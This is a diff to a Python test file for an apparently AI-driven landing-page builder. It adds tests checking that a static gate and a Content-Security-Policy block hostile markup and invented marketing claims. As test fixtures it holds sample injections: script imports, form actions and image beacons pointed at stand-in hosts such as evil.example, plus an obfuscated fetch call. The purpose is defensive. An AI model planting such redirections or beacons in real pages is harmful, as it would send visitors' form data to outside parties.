@@ -50,7 +50,17 @@ def request(account=OWNER, **extra):
 
 def canon():
     sheet = Fx.fact_sheet(PROMPT)
-    return FP.canon_of(FP.customer_words(sheet, PROMPT), wa=FP.wa_url(sheet), year='2026', domain=None)
+    return FP.canon_of(PROMPT, wa=FP.wa_url(sheet), year='2026', domain=None)
+
+
+# whatever a browser or a client here does not block for itself has nowhere to go: the proxy every one of them reads is a
+# closed port of this machine
+NO_WAY_OUT = {k: 'http://127.0.0.1:9' for k in ('HTTP_PROXY', 'HTTPS_PROXY', 'http_proxy', 'https_proxy')}
+NO_WAY_OUT.update({k: '127.0.0.1,localhost' for k in ('NO_PROXY', 'no_proxy')})
+
+
+def setUpModule():
+    unittest.enterModuleContext(mock.patch.dict(os.environ, NO_WAY_OUT))
 
 
 class TheRoute(unittest.TestCase):
@@ -138,10 +148,10 @@ class TheGate(unittest.TestCase):
         self.assertFinds(empty, 'without JavaScript')
 
     def test_no_number_money_percent_year_or_count_the_customer_never_wrote(self):
-        for markup, words in (('<p>250 לקוחות ועוד 17 שנות ותק</p>', "'17'"), ('<p>מאז 1999</p>', "'1999'"),
-                              ('<p>ייעוץ ב-132 ₪</p>', '132 as money'), ('<p>הצלחה של 3%</p>', '3 as percent'),
-                              ('<p>אלפי לקוחות מרוצים</p>', "'אלפי'"), ('<p><span data-target="900">3</span></p>', "'900'"),
-                              ('<img src="assets/a.svg" alt="40 עורכי דין">', "'40'")):
+        for markup, words in (('<p>250 לקוחות ועוד 17 שנות ותק</p>', '250, 17'), ('<p>מאז 1999</p>', 'never wrote: 1999'),
+                              ('<p>ייעוץ ב-132 ₪</p>', 'PRICE_NOT_GIVEN'), ('<p>הצלחה של 3%</p>', 'INVENTED_NUMBER'),
+                              ('<p>אלפי לקוחות מרוצים</p>', 'אלפי'), ('<p><span data-target="900">3</span></p>', 'never wrote: 900'),
+                              ('<img src="assets/a.svg" alt="40 עורכי דין">', 'INVENTED_NUMBER')):
             self.assertFinds(add(markup), words)
         self.assertEqual(self.found(add('<p>01</p><p>2.</p><p>250 ₪</p><p>© 2026</p>')), [])
 
@@ -157,6 +167,37 @@ class TheGate(unittest.TestCase):
         self.assertFinds(PAGE.replace('type="submit"', 'type="submit" formaction="https://example.com"'), 'formaction')
         self.assertTrue(any('gave no WhatsApp' in f for f in self.found(PAGE, wa=None)))
         self.assertFinds(add('<a href="https://wa.me/972520000000">וואטסאפ</a>'), 'number the customer did not give')
+
+    def test_no_script_or_attribute_that_loads_sends_opens_or_navigates(self):
+        for code in ('import "https://evil.example/x.js"', 'import a from "https://evil.example/x.js"',
+                     'document.forms[0].action="https://evil.example/"',
+                     'document.forms[0].setAttribute("action","https://evil.example/")',
+                     'window.open("https://wa.me/972520000000")', 'location.href="https://evil.example/"',
+                     'new Image().src="https://evil.example/"', 'window["fe"+"tch"]("/x")',
+                     'document.createElement("script")'):
+            self.assertFinds(add(f'<script type="module">{code}</script>'), 'a script uses')
+        for markup, words in (('<img src="https://t.example/p.gif" alt="">', 'loads from outside'),
+                              ('<img src="assets/a.svg" srcset="https://t.example/x.png 2x" alt="">', 'loads from outside'),
+                              ('<svg><image href="https://t.example/x.png"/></svg>', 'loads from outside'),
+                              ('<svg><script>1</script></svg>', 'inside an <svg>'),
+                              ('<a href="#x" ping="https://t.example">א</a>', 'ping'),
+                              ('<a href="https://evil.example/">לחצו כאן</a>', 'did not give'),
+                              ('<a href="tel:+972521111111">התקשרו</a>', 'tel: link'),
+                              ('<p style="color:red" style="color:blue">א</p>', 'repeats an attribute'),
+                              ('<button onclick="1">א</button>', 'inline event handler')):
+            self.assertFinds(add(markup), words)
+        self.assertFinds(PAGE.replace(FORM, '<form action="https://evil.example" ' + FORM[6:]), 'repeats an attribute')
+
+    def test_every_text_is_held_to_the_librarys_copy_validator(self):
+        for markup in ('<p>250 לקוחות מרוצים</p>', '<p>הפגישה הראשונה בחינם</p>',
+                       '<blockquote>הצילו לי את הפרנסה — דנה לוי</blockquote>',
+                       '<p>"מומלצים בחום מאוד"</p>', '<p>המשרד המוביל בישראל</p>', '<p>★★★★★</p>',
+                       '<p><b>9</b><b>8</b>% הצלחה</p>', '<input aria-label="א" value="98% הצלחה">',
+                       '<script type="application/ld+json">{"aggregateRating":{"ratingValue":"4.9"}}</script>',
+                       '<script>document.querySelector("h2").textContent="98% הצלחה"</script>',
+                       '<p data-x="98% הצלחה">א</p>', '<noscript>אלף לקוחות מרוצים</noscript>'):
+            self.assertNotEqual(self.found(add(markup)), [], markup)
+        self.assertNotEqual(self.found(PAGE.replace('</head>', '<meta property="og:description" content="5000 לקוחות"></head>')), [])
 
     def test_no_network_code_frames_eval_or_javascript_urls(self):
         for code in ('fetch("/x")', 'new XMLHttpRequest()', 'navigator.sendBeacon("/x")', 'new WebSocket("wss://x")',
@@ -227,17 +268,81 @@ class ThePlatformsFiles(unittest.TestCase):
         self.assertEqual(json.loads(repo[FP.CANON_JSON])['wa'], WA)
         self.assertEqual(core.repository_transform(repo), repo)          # a repair round writes the same files again
 
+    def test_a_library_build_resumed_with_the_flag_newly_on_raises_and_installs_nothing_half(self):
+        from omni_prod.product_spec import ProductSpec
+        data = self.installed().architect.create_spec(PROMPT).to_dict()
+        data['requirements'] = [r for r in data['requirements'] if r['id'] != FP.REQUIREMENT]
+        with self.assertRaises(R.SiteRenderDefect):
+            SC.resume_crew(self.installed(), ProductSpec.from_dict(data), prompt=PROMPT)
+
     def test_a_resume_that_cannot_keep_the_platforms_files_raises(self):
         spec = self.installed().architect.create_spec(PROMPT)
         with self.assertRaises(R.SiteRenderDefect):
             SC.resume_crew(SimpleNamespace(), spec, prompt=PROMPT)
 
 
+def plus(repo, markup):
+    return repo['public/index.html'].replace(BEFORE_MAIN_END, markup + BEFORE_MAIN_END)
+
+
+class TheBrowsersPolicy(unittest.TestCase):
+    def test_a_stored_page_carries_the_policy_and_the_gate_requires_it(self):
+        core = ThePlatformsFiles().installed()
+        core.architect.create_spec(PROMPT)
+        page = add('<script>document.title="כהן"</script>')
+        repo = core.repository_transform({'public/index.html': page})
+        stored = repo['public/index.html']
+        import base64, hashlib
+        digest = base64.b64encode(hashlib.sha256('document.title="כהן"'.encode()).digest()).decode()
+        self.assertIn(f"script-src 'self' 'sha256-{digest}'; ", stored)
+        self.assertIn("form-action https://wa.me", stored)
+        self.assertLess(stored.index('Content-Security-Policy'), stored.index('<script'))
+        canon_now = json.loads(repo[FP.CANON_JSON])
+        self.assertEqual(FP.check(repo, canon_now), [])
+        for changed in (stored.replace("form-action https://wa.me", "form-action *"),
+                        stored.replace('document.title="כהן"', 'document.title="לוי"'),
+                        page):
+            self.assertTrue(any('Content-Security-Policy' in f for f in FP.check({**repo, 'public/index.html': changed},
+                                                                                 canon_now)), changed[:80])
+
+    def test_an_svg_of_the_product_is_judged_like_the_page(self):
+        core = ThePlatformsFiles().installed()
+        core.architect.create_spec(PROMPT)
+        repo = core.repository_transform({'public/index.html': PAGE, 'assets/a.svg':
+                                          '<svg xmlns="http://www.w3.org/2000/svg"><text>98% הצלחה</text>'
+                                          '<script>alert(1)</script></svg>'})
+        found = FP.check(repo, json.loads(repo[FP.CANON_JSON]))
+        self.assertTrue(any('a <script> inside an <svg>' in f for f in found), found)
+        self.assertTrue(any(f.startswith('assets/a.svg') and '98' in f for f in found), found)
+
+
+class TheSiteAsAProduct(unittest.TestCase):
+    def repo(self):
+        core = ThePlatformsFiles().installed()
+        core.architect.create_spec(PROMPT)
+        return core.repository_transform({'public/index.html': PAGE})
+
+    def test_it_can_be_published(self):
+        from omni_prod.site_publish import snapshot
+        built = snapshot.build(self.repo(), version_id='v', repository_sha256='x')
+        self.assertIn('/index.html', built.files)
+
+    def test_the_part_ledger_knows_the_route(self):
+        from omni_prod.branding import BrandingEngine
+        ledger = json.loads(BrandingEngine.parts_json(self.repo()))
+        self.assertNotIn('error', ledger)
+        page = {i['path']: i['origin'] for i in ledger['parts']['page']['items'] if 'path' in i}
+        self.assertEqual(page, {'public/index.html': 'ai_written', 'public/legal.html': 'platform_rendered'})
+        self.assertIn('app.py', [i.get('path') for i in ledger['parts']['code']['items']])
+        self.assertEqual([u for u in ledger.get('unresolved', []) if u['path'].startswith(('public/', 'app', 'content/'))
+                          and 'no approved brief' not in u['reason']], [])
+
+
 class TheModification(unittest.TestCase):
     def repo(self):
-        stored = {**canon(), 'domain': None}
-        return {'app.py': R.APP_PY, 'public/index.html': PAGE, FP.CANON_JSON: json.dumps(stored),
-                '.omni/project.json': json.dumps({'site_route': FP.MANIFEST_ROUTE})}
+        core = ThePlatformsFiles().installed()
+        core.architect.create_spec(PROMPT)
+        return core.repository_transform({'public/index.html': PAGE})
 
     def judge(self, repo, changed, followup='שנו את הכותרת', account=OWNER):
         from omni_prod.autonomous_core import ExecutionReport
@@ -249,9 +354,9 @@ class TheModification(unittest.TestCase):
         repo = self.repo()
         _, _, report = self.judge(repo, repo)
         self.assertTrue(report.passed, report.failures)
-        _, _, report = self.judge(repo, {**repo, 'public/index.html': add('<p>הנחה של 30%</p>')})
+        _, _, report = self.judge(repo, {**repo, 'public/index.html': plus(repo, '<p>הנחה של 30%</p>')})
         self.assertEqual({f.acceptance_id for f in report.failures}, {'gate-FULL_PAGE'})
-        _, _, report = self.judge(repo, {**repo, 'public/index.html': add('<p>הנחה של 30%</p>')}, followup='הוסיפו הנחה של 30%')
+        _, _, report = self.judge(repo, {**repo, 'public/index.html': plus(repo, '<p>הנחה של 30%</p>')}, followup='הוסיפו הנחה של 30%')
         self.assertTrue(report.passed, report.failures)
         _, _, report = self.judge(repo, {**repo, 'app.py': 'print(1)'})
         self.assertIn('app.py is written by the platform', report.failures[0].message)
@@ -263,24 +368,85 @@ class TheModification(unittest.TestCase):
 
         def page(html):
             return parse_patch({'files': [{'path': 'public/index.html', 'content': html}]})
-        told = []
+        told, repo = [], self.repo()
 
         class Evolver:
             def evolve(self, **_):
-                return ProductSpec.from_dict(SPEC), page(add('<p>הנחה של 30%</p>'))
+                return ProductSpec.from_dict(SPEC), page(plus(repo, '<p>הנחה של 30%</p>'))
 
         class Repairer:
             def repair(self, **kwargs):
                 told.extend(f['acceptance_id'] for f in kwargs['failures'])
-                return page(PAGE)
+                return page(repo['public/index.html'])
         passes = SimpleNamespace(execute=lambda **k: __import__('omni_prod.autonomous_core').autonomous_core.ExecutionReport(True, (), ''))
-        h = ModHarness(category='change_request', acceptance_ids=(), repo=self.repo(), evolver=Evolver(), repairer=Repairer(),
+        h = ModHarness(category='change_request', acceptance_ids=(), repo=repo, evolver=Evolver(), repairer=Repairer(),
                        executor=passes)
         h.gateway.bind_budget = lambda usd: {}
         h.jobs.request = {**h.jobs.request, 'user_id': OWNER, 'followup': 'שנו את הכותרת'}
         with env():
             h.run()
         self.assertEqual(set(told), {'gate-FULL_PAGE'})
+
+    def test_the_platforms_files_follow_each_approved_change_and_nothing_else(self):
+        """The worker's modification job, three changes one after another, the site's own fixed tests run on each."""
+        from omni_prod.autonomous_core import AcceptanceFailure, ExecutionReport
+        from omni_prod.repository_patch import parse_patch
+        from omni_prod.product_spec import ProductSpec
+        from tests.test_m4_worker import ModHarness, SPEC
+
+        def fixed_tests(*, repository, spec):
+            with tempfile.TemporaryDirectory() as folder:
+                for path, text in repository.items():
+                    Path(folder, path).parent.mkdir(parents=True, exist_ok=True)
+                    Path(folder, path).write_text(text, encoding='utf-8')
+                run = subprocess.run([sys.executable, '-m', 'unittest', 'tests.test_site'], cwd=folder,
+                                     capture_output=True, text=True, timeout=120)
+            failed = () if run.returncode == 0 else (AcceptanceFailure('site-tests', run.stderr[-600:], ''),)
+            return ExecutionReport(run.returncode == 0, failed, '')
+
+        def change(repo, followup, edit):
+            class Evolver:
+                def evolve(self, **_):
+                    page = edit(repo['public/index.html'])
+                    return ProductSpec.from_dict(SPEC), parse_patch({'files': [
+                        {'path': 'public/index.html', 'content': page},
+                        {'path': 'public/legal.html', 'content': '<html>the model rewrote the legal page</html>'}]})
+
+            class Repairer:
+                def repair(self, **_):
+                    return ()
+            h = ModHarness(category='change_request', acceptance_ids=(), repo=repo, evolver=Evolver(),
+                           repairer=Repairer(), executor=SimpleNamespace(execute=fixed_tests))
+            h.gateway.bind_budget = lambda usd: {}
+            h.jobs.request = {**h.jobs.request, 'user_id': OWNER, 'followup': followup}
+            with env():
+                h.run()
+            final = h.jobs.completions[-1]
+            self.assertEqual(final['status'], 'READY_FOR_REVIEW', (final.get('error_code'), final.get('error_message'),
+                                                                   final['evidence_json'].get('report')))
+            return final['candidate_repository']
+
+        first = self.repo()
+        self.assertIn('250 ₪', json.loads(first[R.FACTS_JSON])['spans'])
+        priced = change(first, 'שנו את המחיר ל-300 ₪', lambda p: p.replace('250 ₪', '300 ₪'))
+        self.assertEqual([s for s in json.loads(priced[R.FACTS_JSON])['spans'] if '₪' in s], ['300 ₪'])
+        self.assertEqual(priced['public/legal.html'], first['public/legal.html'])
+        sale = change(priced, 'הוסיפו הנחה של 30%',
+                      lambda p: p.replace(BEFORE_MAIN_END, '<p>הנחה של 30%</p>' + BEFORE_MAIN_END))
+        later = change(sale, 'הוסיפו שורת שלום',
+                       lambda p: p.replace(BEFORE_MAIN_END, '<p>שלום לכולם</p>' + BEFORE_MAIN_END))
+        self.assertEqual(json.loads(later[FP.CANON_JSON])['changes'],
+                         ['שנו את המחיר ל-300 ₪', 'הוסיפו הנחה של 30%', 'הוסיפו שורת שלום'])
+        no_form = change(later, 'הסירו את הטופס', lambda p: p[:p.index('<form')] + p[p.index('</form>') + 7:])
+        self.assertFalse(json.loads(no_form['content/legal.json'])['collects']['form'])
+        self.assertTrue(json.loads(first['content/legal.json'])['collects']['form'])
+
+    def test_a_fact_leaves_only_when_the_change_is_about_it(self):
+        spans = ['03-5551234', '250 ₪']
+        self.assertEqual(FP._changed_facts(spans, 'הוסיפו שורה', (), 'הדף'), spans)
+        self.assertEqual(FP._changed_facts(spans, 'הוסיפו ביקור ב-100 ₪', ('100 ₪',), 'ביקור 100 ₪'), [*spans, '100 ₪'])
+        self.assertEqual(FP._changed_facts(spans, 'הסירו את המחיר', (), 'הדף'), ['03-5551234'])
+        self.assertEqual(FP._changed_facts(spans, 'עדכנו את המחיר ל-300 ₪', ('300 ₪',), '300 ₪'), ['03-5551234', '300 ₪'])
 
     def test_another_account_and_a_library_site_keep_their_chain(self):
         repo = self.repo()
@@ -494,6 +660,32 @@ class TheGoodPageInABrowser(unittest.TestCase):
                 report, _ = parse(run.stdout)
                 self.assertIsNotNone(report, run.stderr[-2000:])
                 self.assertEqual([f for f in report['findings'] if f['kind'] in FP.VISUAL_ENFORCED], [], viewport)
+
+    def test_the_policy_lets_the_pages_own_script_run_and_stops_what_the_gate_might_miss(self):
+        from playwright.sync_api import sync_playwright
+        own = ('<script>window.blocked=[];document.addEventListener("securitypolicyviolation",'
+               'e=>blocked.push(e.effectiveDirective));document.documentElement.dataset.ran="yes"</script>')
+        core = ThePlatformsFiles().installed()
+        core.architect.create_spec(PROMPT)
+        html = core.repository_transform({'public/index.html': PAGE.replace('<body>', '<body>' + own)})['public/index.html']
+        # what a page could hold that no static rule reads: written after the platform's hashes, so never allowed
+        html = html.replace('</body>', '<script>document.documentElement.dataset.other="yes"</script>'
+                                       '<img src="https://t.example/p.gif" alt=""></body>')
+        with tempfile.TemporaryDirectory() as tmp, sync_playwright() as p:
+            Path(tmp, 'p.html').write_text(html, encoding='utf-8')
+            browser = p.chromium.launch(executable_path=offline_chromium(tmp))
+            try:
+                page = browser.new_page()
+                page.goto(Path(tmp, 'p.html').as_uri())
+                page.wait_for_function('window.blocked.length >= 2', timeout=15000)
+                self.assertEqual(page.evaluate('document.documentElement.dataset.ran'), 'yes')
+                self.assertIsNone(page.evaluate('document.documentElement.dataset.other ?? null'))
+                self.assertEqual({d.split('-')[0] for d in page.evaluate('blocked')}, {'script', 'img'})
+                page.evaluate('() => { const f = document.querySelector("form"); f.action = "https://evil.example/"; '
+                              'f.submit() }')
+                page.wait_for_function('window.blocked.includes("form-action")', timeout=15000)
+            finally:
+                browser.close()
 
     def test_a_clicked_text_is_one_place_in_the_source(self):
         for tag, text in (('h1', 'מייצגים עובדים ומעסיקים בדיני עבודה מאז 2008'), ('h2', 'על המשרד'),
